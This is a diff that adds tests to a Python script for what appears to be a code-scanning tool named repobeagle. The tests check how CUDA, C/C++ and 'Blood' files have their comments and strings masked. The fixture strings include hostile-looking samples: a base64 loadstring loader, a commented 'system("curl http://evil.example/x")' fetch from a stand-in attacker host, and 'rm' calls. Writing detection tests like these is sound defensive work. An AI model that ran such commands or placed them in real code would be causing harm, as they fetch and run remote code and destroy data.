@@ -9,7 +9,7 @@ ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
 import repobeagle as rb
 from repobeagle import capability_graph as cg
-from repobeagle.sourceviews import source_views
+from repobeagle.sourceviews import lang_for_suffix, source_views, source_views_for_suffix
 
 fail = 0
 
@@ -103,6 +103,73 @@ with tempfile.TemporaryDirectory() as td:
         "empty comment does not hide a credential read near a network sink",
         any(f["severity"] == "critical" for f in ex),
         ex,
+    )
+
+# CUDA (.cu/.cuh) uses C-family views: line and block comments, string literals.
+cuda = (
+    "int x = 1; // loadstring(base64.decode(p))\n"
+    '/* system("curl http://evil.example/x") */\n'
+    'const char *u = "https://literal.example.org/x";\n'
+    'system("echo hi");\n'
+)
+for suffix in (".cu", ".cuh"):
+    v = source_views_for_suffix(cuda, suffix)
+    check(f"{suffix}: CUDA maps to cpp", lang_for_suffix(suffix) == "cpp")
+    check(f"{suffix}: views preserve length and newlines", preserved(cuda, v))
+    check(f"{suffix}: complete", v.complete)
+    check(f"{suffix}: line comment is masked", "loadstring" not in v.code_only)
+    check(
+        f"{suffix}: block comment is masked",
+        "evil.example" not in v.code_only and "evil.example" not in v.no_comments,
+    )
+    check(
+        f"{suffix}: string literal is masked in code only",
+        "literal.example.org" not in v.code_only and "literal.example.org" in v.no_comments,
+    )
+    check(f"{suffix}: real call remains", "system(" in v.code_only)
+
+# Blood has // and /// line comments only; /* ... */ is not a comment.
+blood = (
+    "int main() {\n"
+    "  // loadstring(base64.decode(p))\n"
+    '  /// doc: os.execute("hidden")\n'
+    "  /* still code */\n"
+    '  const char *s = "system(\\"rm\\")";\n'
+    "}\n"
+)
+v = source_views_for_suffix(blood, ".blood")
+check("Blood maps to blood", lang_for_suffix(".blood") == "blood")
+check("Blood views preserve length and newlines", preserved(blood, v))
+check("Blood is complete", v.complete)
+check(
+    "Blood // and /// comments are masked",
+    "loadstring" not in v.code_only and "hidden" not in v.code_only,
+)
+check(
+    "Blood /* ... */ is not a comment",
+    "/* still code */" in v.code_only and "/* still code */" in v.no_comments,
+)
+check(
+    "Blood string literal is masked in code only",
+    "system(" not in v.code_only and 'const char *s = "system' in v.no_comments,
+)
+open_block = 'int x = 1;\n/* never closed\nsystem("rm");\n'
+v = source_views_for_suffix(open_block, ".blood")
+check(
+    "Blood unterminated /* is code and stays complete",
+    v.complete and "/* never closed" in v.code_only and "system(" in v.code_only,
+)
+
+# C and C++ keep C-like comment and string masking.
+for suffix in (".c", ".cpp", ".hh"):
+    v = source_views_for_suffix(cuda, suffix)
+    check(f"{suffix}: C-like views preserve length and newlines", preserved(cuda, v))
+    check(f"{suffix}: complete", v.complete)
+    check(f"{suffix}: line comment is masked", "loadstring" not in v.code_only)
+    check(f"{suffix}: block comment is masked", "evil.example" not in v.no_comments)
+    check(
+        f"{suffix}: string literal is masked in code only",
+        "literal.example.org" not in v.code_only and "literal.example.org" in v.no_comments,
     )
 
 sys.exit(fail)
